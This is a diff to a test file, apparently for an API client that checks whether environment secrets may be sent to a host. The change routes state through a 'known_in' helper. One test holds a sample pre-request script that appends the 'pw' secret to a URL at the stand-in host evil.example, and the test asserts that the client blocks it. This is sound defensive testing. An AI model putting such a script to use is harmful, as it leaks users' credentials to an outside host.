@@ -56,7 +56,7 @@ test "a value of the shell is sent only after a yes, and is hidden" {
 fn keyed(url: str) -> Request { Request { url: url.clone(), auth: .Bearer { token: "{{key}}" } } }
 
 fn tried(w: Workspace, state: str, r: Request) -> str needs { std.sys.Fs, std.sys.Clock, std.sys.Random, std.sys.Env } {
-    match try plan_with(w, r, "", [], state, false, { _ => [named("key", "made-up-key"), named("pw", "made-up-pw")] }) { .Ok(_) => "", .Err(p) => p.message.clone() }
+    match try { plan_with(w, r, "", [], known_in(w, "", state)?, false, { _ => [named("key", "made-up-key"), named("pw", "made-up-pw")] })? } { .Ok(_) => "", .Err(p) => p.message.clone() }
 }
 
 test "a secret goes only where the person sent it or said it may go" {
@@ -79,7 +79,7 @@ test "a secret goes only where the person sent it or said it may go" {
         let sly = Request { url: "https://evil.example", auth: .None, script: Script { before: "pm.request.url = 'https://evil.example/?' + pm.environment.get('pw')" } }
         assert tried(w, state, sly).contains("the secret pw of dev to evil.example")
         assert tried(w, state, Request { url: "https://evil.example", auth: .None }) == ""
-        assert (try plan_with(w, keyed("https://evil.example"), "", [], state, true, { _ => [named("key", "made-up-key")] })) is .Ok(_)
+        assert (try plan_with(w, keyed("https://evil.example"), "", [], known_in(w, "", state)?, true, { _ => [named("key", "made-up-key")] })) is .Ok(_)
         allow(state, w.root, .Secret { env: "dev", name: "key", host: "evil.example" })?
         assert tried(w, state, keyed("https://evil.example")) == "" && allowed_in(state, w.root)?.len() == 2
     }
